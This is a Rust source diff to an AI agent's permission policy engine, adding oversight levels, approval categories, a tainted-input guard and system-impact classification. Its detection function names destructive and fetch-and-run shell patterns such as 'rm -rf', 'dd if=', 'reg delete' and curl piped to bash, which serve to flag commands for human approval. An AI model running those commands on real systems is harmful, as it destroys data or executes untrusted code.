@@ -3,7 +3,7 @@ use std::path::{Path, PathBuf};
 
 use agent_mcp::McpToolAnnotations;
 use agent_storage::normalize_absolute_path;
-use agent_types::PermissionTier;
+use agent_types::{ApprovalKind, HitlLevel, PermissionTier};
 use serde_json::Value;
 
 pub const PATH_ARG_KEYS: &[&str] = &[
@@ -39,6 +39,8 @@ pub const PATH_ARG_KEYS: &[&str] = &[
     "pdf_path",
     "csv_path",
     "doc_path",
+    "svg_path",
+    "save_svg_path",
 ];
 
 const ARRAY_PATH_KEYS: &[&str] = &["paths", "directories", "files"];
@@ -55,6 +57,7 @@ const OUTPUT_ONLY_KEYS: &[&str] = &[
     "output_path",
     "out_path",
     "save_path",
+    "save_svg_path",
 ];
 const DIR_OUTPUT_KEYS: &[&str] = &["out_dir", "dir", "folder", "location"];
 const READ_ONLY_KEYS: &[&str] = &[
@@ -71,6 +74,7 @@ const READ_ONLY_KEYS: &[&str] = &[
     "input",
     "source",
     "src",
+    "svg_path",
 ];
 
 #[derive(Debug, Clone)]
@@ -79,15 +83,21 @@ pub struct PolicyEngine {
     flow_tiers: BTreeMap<String, PermissionTier>,
     business_servers: BTreeSet<String>,
     tool_annotations: BTreeMap<String, McpToolAnnotations>,
+    destructive_tools: BTreeSet<String>,
     allow_external_read: bool,
     allowed_read_dirs: Vec<PathBuf>,
+    hitl_level: HitlLevel,
 }
 
 #[derive(Debug, Clone, PartialEq, Eq)]
 pub enum PolicyDecision {
     Allow,
     SnapshotThenAllow { paths: Vec<PathBuf> },
-    RequireApproval { reason: String, tainted_guard: bool },
+    RequireApproval {
+        reason: String,
+        tainted_guard: bool,
+        kind: ApprovalKind,
+    },
     Denied { reason: String },
 }
 
@@ -101,8 +111,10 @@ impl PolicyEngine {
             flow_tiers,
             business_servers: BTreeSet::new(),
             tool_annotations: BTreeMap::new(),
+            destructive_tools: BTreeSet::new(),
             allow_external_read: false,
             allowed_read_dirs: Vec::new(),
+            hitl_level: HitlLevel::Balanced,
         }
     }
 
@@ -116,9 +128,20 @@ impl PolicyEngine {
             flow_tiers,
             business_servers,
             tool_annotations: BTreeMap::new(),
+            destructive_tools: BTreeSet::new(),
             allow_external_read: false,
             allowed_read_dirs: Vec::new(),
+            hitl_level: HitlLevel::Balanced,
         }
+    }
+
+    pub fn with_hitl_level(mut self, level: HitlLevel) -> Self {
+        self.hitl_level = level;
+        self
+    }
+
+    pub fn hitl_level(&self) -> HitlLevel {
+        self.hitl_level
     }
 
     pub fn with_read_policy(
@@ -142,6 +165,11 @@ impl PolicyEngine {
         self
     }
 
+    pub fn with_destructive_tools(mut self, tools: BTreeSet<String>) -> Self {
+        self.destructive_tools = tools;
+        self
+    }
+
     fn override_tier(&self, tool_name: &str) -> Option<PermissionTier> {
         if let Some(tier) = self.flow_tiers.get(tool_name) {
             return Some(*tier);
@@ -161,6 +189,12 @@ impl PolicyEngine {
 
     pub fn classify(&self, tool_name: &str) -> PermissionTier {
         if let Some(tier) = self.override_tier(tool_name) {
+            if tier == PermissionTier::Disabled {
+                return PermissionTier::Disabled;
+            }
+            if is_system_impact_tool(tool_name, None) {
+                return max_tier(tier, PermissionTier::ExternalSideEffect);
+            }
             return tier;
         }
         self.classify_base(tool_name, None)
@@ -179,6 +213,12 @@ impl PolicyEngine {
             return inner;
         }
         if let Some(tier) = self.override_tier(tool_name) {
+            if tier == PermissionTier::Disabled {
+                return PermissionTier::Disabled;
+            }
+            if is_system_impact_tool(tool_name, Some(args)) {
+                return max_tier(tier, PermissionTier::ExternalSideEffect);
+            }
             return tier;
         }
         self.classify_base(tool_name, Some(args))
@@ -187,12 +227,48 @@ impl PolicyEngine {
     fn classify_base(&self, tool_name: &str, args: Option<&Value>) -> PermissionTier {
         if matches!(
             tool_name,
-            "scratch__read_chunk" | "file__inspect" | "file__read_chunk"
+            "scratch__read_chunk"
+                | "read_temp_slice"
+                | "file__inspect"
+                | "file__list_dir"
+                | "file__read_chunk"
+                | "doc__extract_text"
+                | "doc__ooxml_validate"
+                | "doc__ooxml_read_part"
+                | "doc__xlsx_audit"
+                | "doc__pptx_inventory"
+                | "doc__pdf_check_bboxes"
+                | "research__web_search"
+                | "web_search"
+                | "research__web_read_urls"
+                | "web_read_urls"
         ) {
             return PermissionTier::ReadOnly;
         }
-        if tool_name == "board__create_task" {
+        if matches!(tool_name, "research__deep_research" | "deep_research") {
+            let writes_export = args
+                .and_then(|a| a.get("export_format"))
+                .and_then(|v| v.as_str())
+                .is_some_and(|s| !s.trim().is_empty());
+            return if writes_export {
+                PermissionTier::DraftWrite
+            } else {
+                PermissionTier::ReadOnly
+            };
+        }
+        if matches!(
+            tool_name,
+            "board__create_task" | "file__write_text" | "image__render_svg" | "commit_execution_plan"
+        ) {
             return PermissionTier::DraftWrite;
+        }
+        if tool_name == "request_user_checkpoint" {
+            return PermissionTier::ExternalSideEffect;
+        }
+
+        // System-impacting tools are ALWAYS ExternalSideEffect across all HitlLevels.
+        if is_system_impact_tool(tool_name, args) {
+            return PermissionTier::ExternalSideEffect;
         }
 
         let (server, raw_tool) = tool_name
@@ -209,14 +285,41 @@ impl PolicyEngine {
             };
         }
 
-        // Explicit Tier 3 ExternalSideEffect tools
+        // Mail / Zalo outbound external verbs: ExternalSideEffect under Strict/Balanced,
+        // DraftWrite under SystemOnly (tainted guard still enforced in `evaluate`).
         if (server == "mail" && is_mail_external_verb(&raw_tool))
-            || tool_name == "pdf__doc_print"
-            || raw_tool.contains("delete")
-            || matches!(
-                tool_name,
-                "pdf__js_run" | "pdf__js_event" | "pdf__link_run_javascript"
-            )
+            || (server == "zalo" && is_zalo_external_verb(&raw_tool))
+        {
+            return match self.hitl_level {
+                HitlLevel::Strict | HitlLevel::Balanced => PermissionTier::ExternalSideEffect,
+                HitlLevel::SystemOnly => PermissionTier::DraftWrite,
+            };
+        }
+
+        // Local Craft App MCP tools: under Balanced & SystemOnly, never escalate
+        // delete/print/destructive_hint/destructive_tools to ExternalSideEffect;
+        // under Strict, preserve legacy ExternalSideEffect escalation.
+        if is_craft_app_server(server) {
+            if self.hitl_level == HitlLevel::Strict
+                && (tool_name == "pdf__doc_print"
+                    || raw_tool.contains("delete")
+                    || self
+                        .tool_annotations
+                        .get(tool_name)
+                        .and_then(|a| a.destructive_hint)
+                        == Some(true)
+                    || self.destructive_tools.contains(tool_name))
+            {
+                return PermissionTier::ExternalSideEffect;
+            }
+        } else if (raw_tool.contains("delete")
+            || self
+                .tool_annotations
+                .get(tool_name)
+                .and_then(|a| a.destructive_hint)
+                == Some(true)
+            || self.destructive_tools.contains(tool_name))
+            && self.hitl_level != HitlLevel::SystemOnly
         {
             return PermissionTier::ExternalSideEffect;
         }
@@ -233,7 +336,10 @@ impl PolicyEngine {
         // Explicit non-ReadOnly traps (even if MCP annotations claim readOnlyHint=true or verb looks benign)
         if is_non_readonly_trap(tool_name, &raw_tool) {
             return if self.business_servers.contains(server) {
-                PermissionTier::ExternalSideEffect
+                match self.hitl_level {
+                    HitlLevel::Strict | HitlLevel::Balanced => PermissionTier::ExternalSideEffect,
+                    HitlLevel::SystemOnly => PermissionTier::DraftWrite,
+                }
             } else {
                 PermissionTier::DraftWrite
             };
@@ -243,9 +349,13 @@ impl PolicyEngine {
             return PermissionTier::ReadOnly;
         }
 
-        // External Business MCP write/mutate tools default to Tier 3 ExternalSideEffect.
+        // External Business MCP write/mutate tools default to Tier 3 ExternalSideEffect
+        // under Strict & Balanced, and DraftWrite under SystemOnly (unless tainted in evaluate).
         if self.business_servers.contains(server) {
-            PermissionTier::ExternalSideEffect
+            match self.hitl_level {
+                HitlLevel::Strict | HitlLevel::Balanced => PermissionTier::ExternalSideEffect,
+                HitlLevel::SystemOnly => PermissionTier::DraftWrite,
+            }
         } else {
             PermissionTier::DraftWrite
         }
@@ -257,12 +367,14 @@ impl PolicyEngine {
             | "grid__execute_command"
             | "deck__run_command"
             | "fig__run_command"
-            | "cad__execute" => {
+            | "cad__execute"
+            | "mail__execute"
+            | "note__execute" => {
                 let server = tool_name.split_once("__").map(|(s, _)| s).unwrap_or("");
                 let cmd = args.get("command").and_then(|v| v.as_str()).unwrap_or("");
-                classify_internal_command(server, cmd)
+                classify_internal_command(server, cmd, self.hitl_level)
             }
-            "word__batch" | "deck__batch" | "fig__batch" => {
+            "word__batch" | "deck__batch" | "fig__batch" | "mail__batch" => {
                 let server = tool_name.split_once("__").map(|(s, _)| s).unwrap_or("");
                 let Some(arr) = args.get("commands").and_then(|v| v.as_array()) else {
                     return PermissionTier::DraftWrite;
@@ -273,7 +385,41 @@ impl PolicyEngine {
                 let mut worst = PermissionTier::ReadOnly;
                 for item in arr {
                     let cmd = item.get("command").and_then(|v| v.as_str()).unwrap_or("");
-                    worst = max_tier(worst, classify_internal_command(server, cmd));
+                    worst = max_tier(
+                        worst,
+                        classify_internal_command(server, cmd, self.hitl_level),
+                    );
+                }
+                worst
+            }
+            "photo__command_run" | "film__command_run" => {
+                let server = tool_name.split_once("__").map(|(s, _)| s).unwrap_or("");
+                let id = args
+                    .get("id")
+                    .or_else(|| args.get("command"))
+                    .and_then(|v| v.as_str())
+                    .unwrap_or("");
+                classify_internal_command(server, id, self.hitl_level)
+            }
+            "photo__command_batch" | "film__command_batch" => {
+                let server = tool_name.split_once("__").map(|(s, _)| s).unwrap_or("");
+                let Some(arr) = args.get("steps").and_then(|v| v.as_array()) else {
+                    return PermissionTier::DraftWrite;
+                };
+                if arr.is_empty() {
+                    return PermissionTier::DraftWrite;
+                }
+                let mut worst = PermissionTier::ReadOnly;
+                for item in arr {
+                    let id = item
+                        .get("id")
+                        .or_else(|| item.get("command"))
+                        .and_then(|v| v.as_str())
+                        .unwrap_or("");
+                    worst = max_tier(
+                        worst,
+                        classify_internal_command(server, id, self.hitl_level),
+                    );
                 }
                 worst
             }
@@ -331,15 +477,8 @@ impl PolicyEngine {
                 self.classify_with_args(&inner_name, inner_args)
             }
             "cad__command_line" | "cad__script" => {
-                let text = args
-                    .get("text")
-                    .and_then(|v| v.as_str())
-                    .unwrap_or("")
-                    .to_ascii_lowercase();
-                if text
-                    .split(|c: char| !c.is_ascii_alphanumeric() && c != '-' && c != '_')
-                    .any(|tok| matches!(tok, "appload" | "-appload"))
-                {
+                let text = args.get("text").and_then(|v| v.as_str()).unwrap_or("");
+                if is_cad_system_impact_text(text) {
                     PermissionTier::ExternalSideEffect
                 } else {
                     PermissionTier::DraftWrite
@@ -347,6 +486,124 @@ impl PolicyEngine {
             }
             _ => PermissionTier::DraftWrite,
         }
+    }
+
+    fn is_non_system_external_action(&self, tool_name: &str, args: Option<&Value>) -> bool {
+        match tool_name {
+            "craft__craft_call_tool" => {
+                let Some(a) = args else { return false; };
+                let app = a.get("app").and_then(|v| v.as_str()).unwrap_or("");
+                let tool = a.get("tool").and_then(|v| v.as_str()).unwrap_or("");
+                if app.is_empty() || tool.is_empty() {
+                    return false;
+                }
+                let inner = format!("{}__{}", normalize_craft_app_name(app), tool);
+                return self.is_non_system_external_action(&inner, a.get("arguments"));
+            }
+            "pdf__tool_call" => {
+                let Some(a) = args else { return false; };
+                let name = a.get("name").and_then(|v| v.as_str()).unwrap_or("");
+                if name.is_empty() {
+                    return false;
+                }
+                return self.is_non_system_external_action(&format!("pdf__{name}"), a.get("arguments"));
+            }
+            "pdf__command_run" => {
+                let Some(a) = args else { return false; };
+                let id = a.get("id").and_then(|v| v.as_str()).unwrap_or("");
+                if id.is_empty() {
+                    return false;
+                }
+                return self.is_non_system_external_action(&format!("pdf__{id}"), a.get("params"));
+            }
+            "pdf__command_batch" => {
+                let Some(arr) = args.and_then(|a| a.get("steps")).and_then(|v| v.as_array()) else {
+                    return false;
+                };
+                return arr.iter().any(|item| {
+                    let id = item
+                        .get("id")
+                        .or_else(|| item.get("command"))
+                        .and_then(|v| v.as_str())
+                        .unwrap_or("");
+                    !id.is_empty()
+                        && self.is_non_system_external_action(
+                            &format!("pdf__{id}"),
+                            item.get("params"),
+                        )
+                });
+            }
+            "word__execute"
+            | "grid__execute_command"
+            | "deck__run_command"
+            | "fig__run_command"
+            | "cad__execute"
+            | "mail__execute"
+            | "note__execute" => {
+                let server = tool_name.split_once("__").map(|(s, _)| s).unwrap_or("");
+                let cmd = args
+                    .and_then(|a| a.get("command"))
+                    .and_then(|v| v.as_str())
+                    .unwrap_or("");
+                return is_external_internal_command(cmd)
+                    || (server == "mail" && is_mail_external_internal_command(cmd));
+            }
+            "word__batch" | "deck__batch" | "fig__batch" | "mail__batch" => {
+                let server = tool_name.split_once("__").map(|(s, _)| s).unwrap_or("");
+                let Some(arr) = args.and_then(|a| a.get("commands")).and_then(|v| v.as_array()) else {
+                    return false;
+                };
+                return arr.iter().any(|item| {
+                    item.get("command")
+                        .and_then(|v| v.as_str())
+                        .is_some_and(|cmd| {
+                            is_external_internal_command(cmd)
+                                || (server == "mail" && is_mail_external_internal_command(cmd))
+                        })
+                });
+            }
+            "photo__command_run" | "film__command_run" => {
+                let cmd = args
+                    .and_then(|a| a.get("id").or_else(|| a.get("command")))
+                    .and_then(|v| v.as_str())
+                    .unwrap_or("");
+                return is_external_internal_command(cmd);
+            }
+            "photo__command_batch" | "film__command_batch" => {
+                let Some(arr) = args.and_then(|a| a.get("steps")).and_then(|v| v.as_array()) else {
+                    return false;
+                };
+                return arr.iter().any(|item| {
+                    item.get("id")
+                        .or_else(|| item.get("command"))
+                        .and_then(|v| v.as_str())
+                        .is_some_and(is_external_internal_command)
+                });
+            }
+            _ => {}
+        }
+
+        let (server, raw_tool) = tool_name
+            .split_once("__")
+            .map(|(s, t)| (s, t.to_ascii_lowercase()))
+            .unwrap_or(("", tool_name.to_ascii_lowercase()));
+
+        if (server == "mail" && is_mail_external_verb(&raw_tool))
+            || (server == "zalo" && is_zalo_external_verb(&raw_tool))
+        {
+            return true;
+        }
+
+        if self.business_servers.contains(server) {
+            return is_non_readonly_trap(tool_name, &raw_tool)
+                || !is_true_readonly_tool(
+                    tool_name,
+                    &raw_tool,
+                    self.tool_annotations.get(tool_name),
+                );
+        }
+
+        false
     }
 
     pub fn evaluate(
@@ -367,6 +624,19 @@ impl PolicyEngine {
             ));
         }
 
+        if tool_name == "request_user_checkpoint" {
+            let req = crate::builtin::parse_request_user_checkpoint(args)
+                .map_err(|e| format!("Invalid request_user_checkpoint: {e}"))?;
+            return Ok((
+                PolicyDecision::RequireApproval {
+                    reason: crate::builtin::format_checkpoint_approval_summary(&req),
+                    tainted_guard: false,
+                    kind: ApprovalKind::IntermediateCheckpoint,
+                },
+                args.clone(),
+            ));
+        }
+
         let (paths, normalized_args) = extract_and_validate_paths_for_tool(
             tool_name,
             args,
@@ -377,22 +647,64 @@ impl PolicyEngine {
             &self.allowed_read_dirs,
         )?;
 
+        if tier == PermissionTier::DraftWrite
+            && self.hitl_level == HitlLevel::SystemOnly
+            && tainted
+            && self.is_non_system_external_action(tool_name, Some(args))
+        {
+            return Ok((
+                PolicyDecision::RequireApproval {
+                    reason: format!(
+                        "TAINTED INPUT GUARD: Job contains untrusted external data and attempted external action `{tool_name}`"
+                    ),
+                    tainted_guard: true,
+                    kind: ApprovalKind::ExternalAction,
+                },
+                normalized_args,
+            ));
+        }
+
         let decision = match tier {
             PermissionTier::ReadOnly => PolicyDecision::Allow,
             PermissionTier::DraftWrite => PolicyDecision::SnapshotThenAllow { paths },
             PermissionTier::ExternalSideEffect => {
-                let reason = if tainted {
-                    format!(
-                        "TAINTED INPUT GUARD: Job contains untrusted external data and attempted Tier 3 action `{tool_name}`"
-                    )
+                if is_system_impact_tool(tool_name, Some(args)) {
+                    let reason = if tainted {
+                        format!(
+                            "[TAINTED INPUT GUARD] [SYSTEM IMPACT] Job contains untrusted external data and attempted system-impacting tool `{tool_name}`"
+                        )
+                    } else {
+                        format!(
+                            "[SYSTEM IMPACT] Tool `{tool_name}` may modify local OS, shell, processes, or arbitrary code execution and requires human approval"
+                        )
+                    };
+                    PolicyDecision::RequireApproval {
+                        reason,
+                        tainted_guard: tainted,
+                        kind: ApprovalKind::SystemCommand,
+                    }
                 } else {
-                    format!(
-                        "Tier 3 ExternalSideEffect action `{tool_name}` requires human approval"
-                    )
-                };
-                PolicyDecision::RequireApproval {
-                    reason,
-                    tainted_guard: tainted,
+                    let kind = if self.is_non_system_external_action(tool_name, Some(args)) {
+                        ApprovalKind::ExternalAction
+                    } else if is_craft_tool_or_meta(tool_name, args) {
+                        ApprovalKind::DestructiveTool
+                    } else {
+                        ApprovalKind::ExternalAction
+                    };
+                    let reason = if tainted {
+                        format!(
+                            "TAINTED INPUT GUARD: Job contains untrusted external data and attempted Tier 3 action `{tool_name}`"
+                        )
+                    } else {
+                        format!(
+                            "Tier 3 ExternalSideEffect action `{tool_name}` requires human approval"
+                        )
+                    };
+                    PolicyDecision::RequireApproval {
+                        reason,
+                        tainted_guard: tainted,
+                        kind,
+                    }
                 }
             }
             PermissionTier::Disabled => unreachable!("handled above"),
@@ -427,9 +739,483 @@ fn normalize_craft_app_name(app: &str) -> String {
         "photocraft" | "photo" => "photo",
         "vectorcraft" | "vector" => "vector",
         "filmcraft" | "film" => "film",
+        "lightcraft" | "light" => "light",
+        "effectcraft" | "effect" => "effect",
+        "anicraft" | "ani" => "ani",
+        "designcraft" | "design" => "design",
+        "soundcraft" | "sound" => "sound",
+        "texturecraft" | "texture" => "texture",
+        "materialcraft" | "material" => "material",
+        "stencilcraft" | "stencil" => "stencil",
+        "loopcraft" | "loop" => "loop",
+        "skylark" => "skylark",
+        "craft-anything" | "craft_anything" | "craftanything" => "craft-anything",
+        "craft" | "artcraft" => "craft",
         other => other,
     }
     .to_string()
+}
+
+pub fn is_craft_app_server(server: &str) -> bool {
+    let norm = normalize_craft_app_name(server);
+    matches!(
+        norm.as_str(),
+        "word"
+            | "grid"
+            | "deck"
+            | "pdf"
+            | "cad"
+            | "fig"
+            | "note"
+            | "solid"
+            | "photo"
+            | "vector"
+            | "film"
+            | "craft"
+            | "light"
+            | "effect"
+            | "ani"
+            | "design"
+            | "sound"
+            | "texture"
+            | "material"
+            | "stencil"
+            | "loop"
+            | "skylark"
+            | "craft-anything"
+    )
+}
+
+fn is_craft_tool_or_meta(tool_name: &str, args: &Value) -> bool {
+    if tool_name == "craft__craft_call_tool" {
+        let app = args.get("app").and_then(|v| v.as_str()).unwrap_or("");
+        return !app.is_empty() && is_craft_app_server(app);
+    }
+    let server = tool_name.split_once("__").map(|(s, _)| s).unwrap_or("");
+    is_craft_app_server(server)
+}
+
+fn is_system_impact_internal_command(cmd: &str) -> bool {
+    let lower = cmd.trim().to_ascii_lowercase();
+    lower == "appload"
+        || lower == "-appload"
+        || lower.starts_with("plugin.install")
+        || lower.starts_with("plugin.publish")
+}
+
+fn is_external_internal_command(cmd: &str) -> bool {
+    let lower = cmd.trim().to_ascii_lowercase();
+    lower.starts_with("zotero.") || lower.starts_with("collab.")
+}
+
+fn is_mail_external_internal_command(cmd: &str) -> bool {
+    let lower = cmd.trim().to_ascii_lowercase();
+    matches!(
+        lower.as_str(),
+        "mail.send"
+            | "mail.reply"
+            | "mail.forward"
+            | "mail.send_draft"
+            | "message.send"
+            | "message.reply"
+            | "message.forward"
+            | "compose.send"
+    ) || lower.starts_with("mail.send")
+        || lower.starts_with("message.send")
+        || lower.starts_with("compose.send")
+}
+
+fn is_cad_system_impact_text(text: &str) -> bool {
+    let lower = text.to_ascii_lowercase();
+    if lower
+        .split(|c: char| !c.is_ascii_alphanumeric() && c != '-' && c != '_')
+        .any(|tok| {
+            matches!(
+                tok,
+                "appload" | "-appload" | "shell" | "_shell" | "sh" | "startapp" | "netload" | "arx"
+            )
+        })
+    {
+        return true;
+    }
+    has_dangerous_system_payload(text)
+}
+
+fn normalize_ws_lower(s: &str) -> String {
+    let mut out = String::with_capacity(s.len());
+    let mut prev_space = false;
+    for ch in s.chars() {
+        if ch.is_ascii_whitespace() {
+            if !prev_space {
+                out.push(' ');
+                prev_space = true;
+            }
+        } else {
+            for lc in ch.to_lowercase() {
+                out.push(lc);
+            }
+            prev_space = false;
+        }
+    }
+    out
+}
+
+fn contains_cmd_token(haystack: &str, needle: &str) -> bool {
+    let mut start = 0;
+    while let Some(idx) = haystack[start..].find(needle) {
+        let abs = start + idx;
+        let boundary_ok = abs == 0
+            || matches!(
+                haystack[..abs].chars().next_back(),
+                Some(' ' | ';' | '|' | '&' | '(' | '\n' | '\r' | '\t' | '"' | '\'')
+            );
+        if boundary_ok {
+            return true;
+        }
+        start = abs + needle.len();
+    }
+    false
+}
+
+fn has_dangerous_system_payload(raw: &str) -> bool {
+    let norm = normalize_ws_lower(raw);
+    norm.contains("rm -rf")
+        || norm.contains("rm -fr")
+        || (norm.contains("remove-item") && norm.contains("-recurse"))
+        || norm.contains("del /s")
+        || norm.contains("del /f")
+        || norm.contains("rd /s")
+        || norm.contains("rmdir /s")
+        || contains_cmd_token(&norm, "format ")
+        || contains_cmd_token(&norm, "diskpart")
+        || contains_cmd_token(&norm, "mkfs")
+        || norm.contains("dd if=")
+        || contains_cmd_token(&norm, "bcdedit")
+        || norm.contains("reg delete")
+        || norm.contains("reg add")
+        || norm.contains("sc delete")
+        || norm.contains("net user")
+        || contains_cmd_token(&norm, "shutdown")
+        || norm.contains("restart-computer")
+        || norm.contains("taskkill /f")
+        || norm.contains("stop-process")
+        || contains_cmd_token(&norm, "icacls")
+        || contains_cmd_token(&norm, "takeown")
+        || norm.contains("chmod 777")
+        || (contains_cmd_token(&norm, "curl ")
+            && (norm.contains("| sh")
+                || norm.contains("| bash")
+                || norm.contains("|sh")
+                || norm.contains("|bash")))
+        || norm.contains("invoke-expression")
+        || contains_cmd_token(&norm, "iex ")
+}
+
+pub fn is_system_impact_tool(tool_name: &str, args: Option<&Value>) -> bool {
+    // Unwrap Craft meta-executors first
+    match tool_name {
+        "craft__craft_call_tool" => {
+            let Some(a) = args else {
+                return false;
+            };
+            let app = a.get("app").and_then(|v| v.as_str()).unwrap_or("");
+            let tool = a.get("tool").and_then(|v| v.as_str()).unwrap_or("");
+            if app.is_empty() || tool.is_empty() {
+                return false;
+            }
+            let norm_app = normalize_craft_app_name(app);
+            let inner_name = format!("{norm_app}__{tool}");
+            return is_system_impact_tool(&inner_name, a.get("arguments"));
+        }
+        "pdf__tool_call" => {
+            let Some(a) = args else {
+                return false;
+            };
+            let name = a.get("name").and_then(|v| v.as_str()).unwrap_or("");
+            if name.is_empty() {
+                return false;
+            }
+            return is_system_impact_tool(&format!("pdf__{name}"), a.get("arguments"));
+        }
+        "pdf__command_run" => {
+            let Some(a) = args else {
+                return false;
+            };
+            let id = a.get("id").and_then(|v| v.as_str()).unwrap_or("");
+            if id.is_empty() {
+                return false;
+            }
+            return is_system_impact_tool(&format!("pdf__{id}"), a.get("params"));
+        }
+        "pdf__command_batch" => {
+            let Some(arr) = args.and_then(|a| a.get("steps")).and_then(|v| v.as_array()) else {
+                return false;
+            };
+            return arr.iter().any(|item| {
+                let id = item
+                    .get("id")
+                    .or_else(|| item.get("command"))
+                    .and_then(|v| v.as_str())
+                    .unwrap_or("");
+                !id.is_empty() && is_system_impact_tool(&format!("pdf__{id}"), item.get("params"))
+            });
+        }
+        "word__execute"
+        | "grid__execute_command"
+        | "deck__run_command"
+        | "fig__run_command"
+        | "cad__execute"
+        | "mail__execute"
+        | "note__execute" => {
+            let Some(cmd) = args.and_then(|a| a.get("command")).and_then(|v| v.as_str()) else {
+                return false;
+            };
+            return is_system_impact_internal_command(cmd);
+        }
+        "word__batch" | "deck__batch" | "fig__batch" | "mail__batch" => {
+            let Some(arr) = args.and_then(|a| a.get("commands")).and_then(|v| v.as_array()) else {
+                return false;
+            };
+            return arr.iter().any(|item| {
+                item.get("command")
+                    .and_then(|v| v.as_str())
+                    .is_some_and(is_system_impact_internal_command)
+            });
+        }
+        "photo__command_run" | "film__command_run" => {
+            let Some(cmd) = args
+                .and_then(|a| a.get("id").or_else(|| a.get("command")))
+                .and_then(|v| v.as_str())
+            else {
+                return false;
+            };
+            return is_system_impact_internal_command(cmd);
+        }
+        "photo__command_batch" | "film__command_batch" => {
+            let Some(arr) = args.and_then(|a| a.get("steps")).and_then(|v| v.as_array()) else {
+                return false;
+            };
+            return arr.iter().any(|item| {
+                item.get("id")
+                    .or_else(|| item.get("command"))
+                    .and_then(|v| v.as_str())
+                    .is_some_and(is_system_impact_internal_command)
+            });
+        }
+        "cad__command_line" | "cad__script" => {
+            let Some(text) = args.and_then(|a| a.get("text")).and_then(|v| v.as_str()) else {
+                return false;
+            };
+            return is_cad_system_impact_text(text);
+        }
+        _ => {}
+    }
+
+    let (server, raw_tool) = tool_name
+        .split_once("__")
+        .map(|(s, t)| (s.to_ascii_lowercase(), t.to_ascii_lowercase()))
+        .unwrap_or_else(|| (String::new(), tool_name.to_ascii_lowercase()));
+
+    // (b) Arbitrary code/plugin execution inside Craft apps
+    if matches!(
+        tool_name,
+        "pdf__js_run" | "pdf__js_event" | "pdf__link_run_javascript"
+    ) {
+        return true;
+    }
+
+    // (a) System/shell/OS servers
+    if matches!(
+        server.as_str(),
+        "shell" | "bash" | "sh" | "cmd" | "powershell" | "pwsh" | "terminal" | "exec"
+    ) && (is_non_readonly_trap(tool_name, &raw_tool)
+        || !is_true_readonly_tool(tool_name, &raw_tool, None))
+    {
+        return true;
+    }
+    if matches!(
+        server.as_str(),
+        "system" | "os" | "host" | "process" | "registry" | "service" | "disk" | "admin" | "sys"
+    ) && (is_non_readonly_trap(tool_name, &raw_tool)
+        || !is_true_readonly_tool(tool_name, &raw_tool, None))
+    {
+        return true;
+    }
+
+    // (c) System-impacting raw tool names on any non-Craft server
+    if !is_craft_app_server(&server)
+        && matches!(
+            raw_tool.as_str(),
+            "run_shell"
+                | "exec_shell"
+                | "execute_shell"
+                | "shell_exec"
+                | "system_exec"
+                | "run_powershell"
+                | "run_bash"
+                | "run_cmd"
+                | "spawn_process"
+                | "kill_process"
+                | "terminate_process"
+                | "format_disk"
+                | "wipe_disk"
+                | "shutdown"
+                | "reboot"
+                | "reg_write"
+                | "reg_delete"
+                | "registry_write"
+                | "registry_delete"
+                | "install_service"
+                | "delete_service"
+                | "stop_service"
+                | "chmod"
+                | "chown"
+                | "sudo"
+                | "elevate"
+                | "modify_env"
+                | "set_system_env"
+                | "install_package"
+                | "uninstall_package"
+        )
+    {
+        return true;
+    }
+
+    // (d) Dangerous local-system command payloads ONLY on command-like keys of
+    // system/exec tools or non-Craft command runners — never on document authoring tools.
+    if !is_craft_app_server(&server)
+        && !matches!(
+            server.as_str(),
+            "file" | "doc" | "image" | "board" | "scratch" | "mail" | "zalo"
+        )
+        && !matches!(
+            tool_name,
+            "read_temp_slice" | "commit_execution_plan" | "request_user_checkpoint"
+        )
+        && let Some(a) = args
+    {
+        for key in ["command", "cmd", "script", "shell", "code", "exec"] {
+            if let Some(val) = a.get(key).and_then(|v| v.as_str())
+                && has_dangerous_system_payload(val)
+            {
+                return true;
+            }
+        }
+    }
+
+    false
+}
+
+pub fn classify_approval_kind(tool_name: &str, args: &Value, summary: &str) -> ApprovalKind {
+    if tool_name == "request_user_checkpoint" || summary.starts_with("[INTERMEDIATE CHECKPOINT]") {
+        return ApprovalKind::IntermediateCheckpoint;
+    }
+    if is_system_impact_tool(tool_name, Some(args)) || summary.contains("[SYSTEM IMPACT]") {
+        return ApprovalKind::SystemCommand;
+    }
+
+    // Unwrap meta-executors to classify non-system approvals cleanly
+    match tool_name {
+        "craft__craft_call_tool" => {
+            let app = args.get("app").and_then(|v| v.as_str()).unwrap_or("");
+            let tool = args.get("tool").and_then(|v| v.as_str()).unwrap_or("");
+            if !app.is_empty() && !tool.is_empty() {
+                let inner = format!("{}__{}", normalize_craft_app_name(app), tool);
+                let inner_args = args.get("arguments").unwrap_or(&Value::Null);
+                return classify_approval_kind(&inner, inner_args, summary);
+            }
+        }
+        "pdf__tool_call" => {
+            let name = args.get("name").and_then(|v| v.as_str()).unwrap_or("");
+            if !name.is_empty() {
+                let inner = format!("pdf__{name}");
+                let inner_args = args.get("arguments").unwrap_or(&Value::Null);
+                return classify_approval_kind(&inner, inner_args, summary);
+            }
+        }
+        "pdf__command_run" => {
+            let id = args.get("id").and_then(|v| v.as_str()).unwrap_or("");
+            if !id.is_empty() {
+                let inner = format!("pdf__{id}");
+                let inner_args = args.get("params").unwrap_or(&Value::Null);
+                return classify_approval_kind(&inner, inner_args, summary);
+            }
+        }
+        "word__execute"
+        | "grid__execute_command"
+        | "deck__run_command"
+        | "fig__run_command"
+        | "cad__execute"
+        | "mail__execute"
+        | "note__execute" => {
+            let server = tool_name.split_once("__").map(|(s, _)| s).unwrap_or("");
+            let cmd = args.get("command").and_then(|v| v.as_str()).unwrap_or("");
+            if is_external_internal_command(cmd)
+                || (server == "mail" && is_mail_external_internal_command(cmd))
+            {
+                return ApprovalKind::ExternalAction;
+            }
+            return ApprovalKind::DestructiveTool;
+        }
+        "word__batch" | "deck__batch" | "fig__batch" | "mail__batch" => {
+            let server = tool_name.split_once("__").map(|(s, _)| s).unwrap_or("");
+            if let Some(arr) = args.get("commands").and_then(|v| v.as_array())
+                && arr.iter().any(|item| {
+                    item.get("command")
+                        .and_then(|v| v.as_str())
+                        .is_some_and(|cmd| {
+                            is_external_internal_command(cmd)
+                                || (server == "mail" && is_mail_external_internal_command(cmd))
+                        })
+                })
+            {
+                return ApprovalKind::ExternalAction;
+            }
+            return ApprovalKind::DestructiveTool;
+        }
+        "photo__command_run" | "film__command_run" => {
+            let cmd = args
+                .get("id")
+                .or_else(|| args.get("command"))
+                .and_then(|v| v.as_str())
+                .unwrap_or("");
+            if is_external_internal_command(cmd) {
+                return ApprovalKind::ExternalAction;
+            }
